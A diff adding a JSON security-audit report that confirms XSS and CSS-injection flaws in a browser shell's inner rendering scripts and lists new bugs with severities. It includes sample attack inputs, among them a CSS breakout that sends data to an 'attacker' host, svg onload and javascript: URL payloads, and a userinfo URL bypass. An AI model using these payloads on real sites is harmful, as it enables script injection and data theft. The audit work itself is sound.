@@ -1,0 +1,128 @@
+{
+  "verifications": [
+    {
+      "file": ".nixstring_shell/inner/render_engine.js",
+      "line": 28,
+      "fn_name": "renderHtml",
+      "claim": "html injected via innerHTML with NO sanitize() call; bypasses sandbox.js",
+      "verdict": "confirmed",
+      "evidence": "Line 35: `wrapper.innerHTML = html;` — the html argument is assigned directly to innerHTML. No call to window.innerSandbox.sanitize() anywhere in the function. The module never imports or references sandbox.js. sandbox.js is dead-coded by this renderer.",
+      "real_severity": "high"
+    },
+    {
+      "file": ".nixstring_shell/inner/dom_host.js",
+      "line": 20,
+      "fn_name": "sandboxHtml",
+      "claim": "misleadingly named; uses host.innerHTML = html directly, no sanitize()",
+      "verdict": "confirmed",
+      "evidence": "Line 20-23: `function sandboxHtml(html) { const host = createHost('inner-sandbox'); host.innerHTML = html; return host; }` — despite the name 'sandboxHtml', no sanitization occurs; raw html is assigned to innerHTML on a div appended to the route-mount/viewport.",
+      "real_severity": "high"
+    },
+    {
+      "file": ".nixstring_shell/inner/client_render.js",
+      "line": 69,
+      "fn_name": "mount",
+      "claim": "wrap.innerHTML = r.html, no sanitize()",
+      "verdict": "confirmed",
+      "evidence": "Line 76: `wrap.innerHTML = r.html;` — r.html is the response body from POST /gui/render (line 62). Server response is injected into the DOM without any client-side sanitization. If the backend is compromised, MITM'd, or a server-side bug reflects user input, this is a direct XSS.",
+      "real_severity": "high"
+    },
+    {
+      "file": ".nixstring_shell/inner/content_router.js",
+      "line": 13,
+      "fn_name": "handlers.raw",
+      "claim": "passes html straight to renderHtml (no sanitize)",
+      "verdict": "confirmed",
+      "evidence": "Line 13-15: `async raw(html) { return window.innerRender?.renderHtml(html, { title: 'raw' }); }` — the raw handler forwards the html payload verbatim to renderHtml, which itself does not sanitize (see verification #1). The 'raw' content type is a no-sanitize passthrough end-to-end.",
+      "real_severity": "high"
+    },
+    {
+      "file": ".nixstring_shell/inner/sandbox.js",
+      "line": 11,
+      "fn_name": "sanitize",
+      "claim": "incomplete blocklist (only onerror/onload/onclick/onmouseover/eval; misses oninput/onfocus/ontoggle/onanimationstart, javascript: URLs, <svg onload>, <style>, data: URLs)",
+      "verdict": "confirmed",
+      "evidence": "Line 8: `const BLOCKED_TAGS = ['script', 'iframe', 'object', 'embed', 'form'];` — missing <svg>, <style>, <link>, <meta>, <base>, <math>, <template>. Line 9: `const BLOCKED_ATTRS = ['onerror', 'onload', 'onclick', 'onmouseover', 'eval'];` — 'eval' is not an HTML attribute (dead entry, suggests author confusion); oninput/onfocus/ontoggle/onanimationstart/onpointer*/onwheel/oncopy/oncut/onpaste/formaction/xlink:href/src/href/style are all unfiltered. No URL-protocol filtering on href/src, so javascript: and data:text/html URLs survive. <svg onload=...> survives (svg not blocked, and even if it were, onload is blocked only on already-blocked tags). <style>@import url(...) or <style>*{background:url(javascript:...)} survives entirely.",
+      "real_severity": "high"
+    }
+  ],
+  "new_bugs": [
+    {
+      "file": ".nixstring_shell/inner/client_render.js",
+      "line": 96,
+      "fn_name": "applyTheme",
+      "bug": "CSS injection via raw customCss concatenation. `if (customCss) root.push(customCss);` appends an unescaped server-supplied string directly into the stylesheet that is then assigned to style.textContent. customCss can contain arbitrary CSS rules including @import, url() exfiltration, and rules that restyle/hide chrome security indicators. The theme is bootstrapped from /gui/theme on DOMContentLoaded (line 113) and updated via nixstring.theme() (line 82-88), so any backend compromise or reflected input in the theme spec immediately injects stylesheet-wide CSS into the chrome document.",
+      "severity": "high"
+    },
+    {
+      "file": ".nixstring_shell/inner/client_render.js",
+      "line": 92,
+      "fn_name": "applyTheme",
+      "bug": "CSS injection via unsanitized vars keys and values. `for (const [k, v] of Object.entries(vars)) { root.push(`  --${k}: ${v};`); }` interpolates both k and v into a CSS template literal with no escaping. A value like `red; } * { background: url(http://attacker/?leak=) } :root { --x: 1` breaks out of the :root block and injects arbitrary rules across the whole document. Same flaw mirrored in render_engine.js applyTheme.",
+      "severity": "high"
+    },
+    {
+      "file": ".nixstring_shell/inner/render_engine.js",
+      "line": 54,
+      "fn_name": "applyTheme",
+      "bug": "CSS injection via unsanitized vars. `for (const [k, v] of Object.entries(vars)) lines.push(`  --${k}: ${v};`);` then `style.textContent = lines.join('\\n');`. Neither k nor v is escaped; a crafted value breaks out of the :root{} block and injects document-wide CSS. vars comes from the MCP/backend theme pipeline (gui_update_theme).",
+      "severity": "high"
+    },
+    {
+      "file": ".nixstring_shell/inner/render_engine.js",
+      "line": 16,
+      "fn_name": "mount",
+      "bug": "Silent fallback to document.body. `return document.getElementById(MOUNT_ID) || viewport() || document.body;` — if both 'route-mount' and 'viewport' are missing, renderHtml/clear operate on document.body. renderHtml's clear() would then wipe the entire chrome body (innerHTML=''), destroying the browser chrome, and replace it with untrusted rendered content. A missing mount id turns the content renderer into a chrome-destroying footgun.",
+      "severity": "medium"
+    },
+    {
+      "file": ".nixstring_shell/inner/client_render.js",
+      "line": 30,
+      "fn_name": "_tpl",
+      "bug": "Template substitution does not HTML-escape data values. `return data[k] !== undefined ? data[k] : '';` directly returns data[k] into the template string. If _tpl output is ever fed to innerHTML (the surrounding module's primary output channel — render/mount both use innerHTML), any data value containing HTML becomes XSS. _tpl is currently unused inside the file but is reachable as a closure primitive and is a latent XSS sink waiting for a caller.",
+      "severity": "medium"
+    },
+    {
+      "file": ".nixstring_shell/inner/sandbox.js",
+      "line": 9,
+      "fn_name": "sanitize",
+      "bug": "BLOCKED_ATTRS contains 'eval', which is not an HTML attribute — it is a JavaScript function. el.hasAttribute('eval') will never match, so the entry is dead. This indicates the author conflated JS-builtin names with HTML event-handler attributes, which is the same class of mistake that produced the incomplete blocklist in claim 5. No attribute named 'eval' exists in HTML; the real risk (inline event handlers) is correspondingly under-filtered.",
+      "severity": "low"
+    },
+    {
+      "file": ".nixstring_shell/inner/sandbox.js",
+      "line": 13,
+      "fn_name": "sanitize",
+      "bug": "DOMParser-based parse does not traverse <template> content. doc.querySelectorAll('script') and querySelectorAll('*') do not descend into HTMLTemplateElement.content (a separate DocumentFragment). A payload like `<template><script>...</script></template>` survives sanitize; the script tag is preserved inside the template fragment and is re-serialized into the output by doc.body.innerHTML. Scripts do not auto-execute on innerHTML assignment, but the script text is preserved and any non-script payload inside the template (e.g., <template><img onerror=...></template>) is also preserved unfiltered.",
+      "severity": "medium"
+    },
+    {
+      "file": ".nixstring_shell/inner/content_router.js",
+      "line": 41,
+      "fn_name": "basement:tab:switch handler",
+      "bug": "Navigation allowlist regex is too loose and is bypassed by userinfo. `/^https?:\\/\\/.test(url)` matches `https://attacker@real-target/` and any URL with an `@` userinfo prefix, and only checks the scheme prefix — it does not validate the host. Combined with handlers.url → window.__atlas.host_navigate(url), this allows an attacker-controlled tab URL (e.g., from a crafted tab event or a malicious page that dispatches basement:tab:switch) to navigate the host webview to any http(s) URL with no host allowlist — an open-redirect / arbitrary-navigation primitive in the browser shell.",
+      "severity": "medium"
+    },
+    {
+      "file": ".nixstring_shell/inner/dom_host.js",
+      "line": 31,
+      "fn_name": "queryWithin",
+      "bug": "Selector injection. `host.querySelectorAll(selector)` accepts an arbitrary caller-supplied selector with no validation. A malformed or `*` selector is not directly code-executable, but combined with the unsanitized host innerHTML (sandboxHtml), an attacker who controls both the rendered HTML and the selector can probe the rendered DOM for injected elements. Low direct impact, but it amplifies the sandboxHtml XSS by giving the attacker a post-injection query API on the same host.",
+      "severity": "low"
+    },
+    {
+      "file": ".nixstring_shell/inner/mcp_animator.js",
+      "line": 12,
+      "fn_name": "animate",
+      "bug": "Unvalidated selector passed to document.querySelectorAll. The animator operates on the whole document (not scoped to the inner host), so an MCP/animate instruction with a selector like `#omnibar, .tab-close` can animate and visually hijack basement chrome elements (e.g., fade out security indicators via fadeIn). There is no scope restriction to the viewport/inner host, despite the file's stated contract of only animating rendered content.",
+      "severity": "medium"
+    },
+    {
+      "file": ".nixstring_shell/inner/css_animator.js",
+      "line": 19,
+      "fn_name": "transitionVar",
+      "bug": "Property-name injection in transition shorthand. `scope.style.setProperty('transition', `${name} ${duration}ms ease`)` interpolates the unescaped name into the transition value. A name like `--x 0ms, --y 100ms, transform` injects extra transition properties on document.documentElement, allowing an attacker to manipulate the transition behavior of arbitrary CSS variables on the root element. Limited direct code execution but enables UI-redressing transitions.",
+      "severity": "low"
+    }
+  ]
+}
